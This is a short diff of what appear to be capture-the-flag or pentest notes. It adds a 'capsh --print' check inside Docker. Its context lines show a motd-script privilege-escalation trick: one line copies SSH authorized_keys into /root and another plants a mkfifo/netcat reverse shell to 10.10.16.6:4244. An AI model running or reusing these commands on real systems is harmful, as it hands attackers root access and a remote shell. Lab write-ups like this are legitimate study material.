@@ -123,3 +123,8 @@ Start with a small terminal or `stty rows 3`
 echo "cp /home/sysadmin/.ssh/authorized_keys /root/.ssh/" >> 00-header # /etc/update-motd.d/00-header
 echo "rm /tmp/g;mkfifo /tmp/g;cat /tmp/g|sh -i 2>&1|nc 10.10.16.6 4244 >/tmp/g" >> /etc/update-motd.d/00-header  # Seeing close the /g here
 ```
+
+# Inside docker
+```
+capsh --print
+```
